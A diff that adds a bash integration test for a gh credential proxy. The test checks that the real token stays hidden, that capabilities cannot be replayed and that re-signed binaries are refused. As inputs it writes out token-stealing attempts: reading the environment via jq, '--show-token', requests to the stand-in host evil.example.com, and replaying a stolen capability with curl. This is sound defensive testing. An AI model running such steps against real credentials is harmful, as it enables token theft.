@@ -1,0 +1,111 @@
+#!/bin/bash
+# End-to-end check of the gh proxy with the DEBUG build: fake token, temporary support folder,
+# a local plain-HTTP upstream, the real gh binary. Touches no keychain, raises no Touch ID.
+#   Tests/integration/proxy.sh
+# DEVLOGIN_IT_TMP: where the temporary folder goes (default /tmp; socket paths must stay short).
+set -uo pipefail
+cd "$(dirname "$0")/../.."
+
+GH_REAL=${GH_REAL:-/opt/homebrew/Cellar/gh/2.97.0/bin/gh}
+swift build >/dev/null || exit 1
+BIN=$PWD/.build/debug/devlogin
+T=$(mktemp -d "${DEVLOGIN_IT_TMP:-/tmp}/dlit.XXXX")
+S=$T/s
+mkdir -p "$S" "$T/bin"
+chmod 700 "$S"
+
+python3 -I Tests/integration/fake_upstream.py "$T/upstream.log" "$T/port" &
+UPSTREAM=$!
+cleanup() {
+    "$BIN" __stop-agent >/dev/null 2>&1
+    kill "$UPSTREAM" 2>/dev/null
+    wait "$UPSTREAM" 2>/dev/null
+    rm -rf "$T"
+}
+trap cleanup EXIT
+for _ in $(seq 50); do [[ -s $T/port ]] && break; sleep 0.1; done
+
+export DEVLOGIN_DEBUG_FAKE_TOKEN=REALFAKE DEVLOGIN_DEBUG_SUPPORT_DIR=$S
+export DEVLOGIN_DEBUG_UPSTREAM=http://127.0.0.1:$(cat "$T/port")
+unset GH_TOKEN GITHUB_TOKEN DEVLOGIN_NO_PROMPT
+
+fails=0
+pass() { echo "ok    $1"; }
+fail() { echo "FAIL  $1${2:+: $2}"; fails=$((fails + 1)); }
+expect() { # name, command output, pattern
+    if grep -qE -- "$3" <<<"$2"; then pass "$1"; else fail "$1" "$(head -c 300 <<<"$2")"; fi
+}
+
+echo REALFAKE | "$BIN" secret add gh --exec "$GH_REAL" --env GH_TOKEN >/dev/null || { echo "secret add failed"; exit 1; }
+"$BIN" secret setup-gh --user tester >/dev/null
+"$BIN" unlock gh >/dev/null || { echo "unlock failed"; exit 1; }
+export DL_SOCK=$S/gh.sock
+
+out=$("$BIN" exec gh -- api user 2>&1)
+expect "gh api user reaches upstream" "$out" '"login": ?"tester"'
+expect "upstream got the real token" "$(tail -1 "$T/upstream.log")" '"Authorization": "token REALFAKE"'
+
+"$BIN" exec gh -- api slow >/dev/null 2>&1 &
+SLOW=$!
+sleep 0.8
+GHPID=$(pgrep -f "$GH_REAL api slow" | head -1)
+ENV_OF_GH=$(ps -wwE -o command= -p "$GHPID" 2>/dev/null)
+expect "gh's environment holds only the capability" "$ENV_OF_GH" 'GH_TOKEN=dlcap_[0-9a-f]{64}'
+if grep -q REALFAKE <<<"$ENV_OF_GH"; then fail "real token absent from gh's environment"; else pass "real token absent from gh's environment"; fi
+CAP=$(grep -oE 'GH_TOKEN=dlcap_[0-9a-f]{64}' <<<"$ENV_OF_GH" | head -1 | cut -d= -f2)
+wait "$SLOW"
+
+out=$("$BIN" exec gh -- api x --jq '$ENV.GH_TOKEN' 2>&1)
+expect "--jq \$ENV refused" "$out" 'may not read the environment'
+out=$("$BIN" exec gh -- auth status --show-token 2>&1)
+expect "auth status --show-token refused" "$out" 'refusing to print the token'
+out=$("$BIN" exec gh -- api --hostname evil.example.com user 2>&1)
+expect "--hostname refused" "$out" 'hostname is off'
+
+out=$(/usr/bin/curl -s --unix-socket "$S/gh.sock" -H "Authorization: token $CAP" http://api.github.com/user 2>&1)
+expect "curl with a stolen capability is refused" "$out" 'no gh session'
+out=$(GH_CONFIG_DIR=$S/gh GH_TOKEN=$CAP "$GH_REAL" api user 2>&1)
+expect "a second gh with a stolen capability is refused" "$out" 'no gh session'
+
+out=$("$BIN" exec gh -- api graphql -f query='mutation { createCommitOnBranch(input: {}) { clientMutationId } }' 2>&1)
+expect "GraphQL createCommitOnBranch refused with its rule" "$out" 'mutation createCommitOnBranch not allowed'
+out=$("$BIN" exec gh -- api -X PUT repos/a/b/contents/x -f message=x 2>&1)
+expect "contents write refused" "$out" 'never allowed'
+
+# A fake gh, built here, for what gh itself can't do.
+clang -O0 -o "$T/bin/gh" Tests/integration/fake_gh.c 2>/dev/null || { fail "build fake gh"; exit 1; }
+echo REALFAKE | "$BIN" secret add fake --exec "$T/bin/gh" --env GH_TOKEN >/dev/null
+"$BIN" unlock fake >/dev/null
+out=$("$BIN" exec fake -- once api.github.com /user 2>&1)
+expect "fake gh in its own session works" "$out" '200'
+out=$("$BIN" exec fake -- once evil.example.com /user 2>&1)
+expect "unknown host gets 421" "$out" '421'
+out=$("$BIN" exec fake -- exec api.github.com /user 2>&1)
+expect "connect, then exec: second request refused" "$(sed -n 2p <<<"$out")" '403'
+expect "connect, then exec: first request served" "$(sed -n 1p <<<"$out")" '200'
+
+"$BIN" exec fake -- wait api.github.com /user >"$T/wait.out" 2>&1 &
+WAITER=$!
+sleep 0.4
+"$BIN" lock >/dev/null
+wait "$WAITER"
+expect "locked window answers 403 locked" "$(cat "$T/wait.out")" '403'
+start=$(date +%s)
+out=$(DEVLOGIN_NO_PROMPT=1 "$BIN" exec fake -- once api.github.com /user 2>&1)
+expect "DEVLOGIN_NO_PROMPT=1 fails fast when locked" "$out" 'is locked'
+(( $(date +%s) - start <= 2 )) && pass "…within 2 s" || fail "…within 2 s"
+
+"$BIN" unlock fake >/dev/null
+codesign -f -s - --identifier evil.re-signed "$T/bin/gh" 2>/dev/null
+out=$(DEVLOGIN_NO_PROMPT=1 "$BIN" exec fake -- once api.github.com /user 2>&1)
+expect "re-signed binary: quiet repin message" "$out" 'changed, run `devlogin repin fake`'
+out=$(DEVLOGIN_DEBUG_SKIP_STATIC_PIN=1 "$BIN" exec fake -- once api.github.com /user 2>&1)
+expect "re-signed binary: agent refuses by cdhash" "$out" '403'
+expect "…logged as cdhash" "$(tail -1 "$S/proxy.log")" 'cdhash'
+
+if grep -qE "REALFAKE|$CAP" "$S/proxy.log"; then fail "proxy.log holds no token or capability"; else pass "proxy.log holds no token or capability"; fi
+if grep -q "Set-Cookie" <<<"$("$BIN" exec gh -- api -i user 2>&1)"; then fail "Set-Cookie stripped"; else pass "Set-Cookie stripped"; fi
+
+echo
+[[ $fails -eq 0 ]] && echo "all passed" || echo "$fails failed"
+exit $((fails > 0))
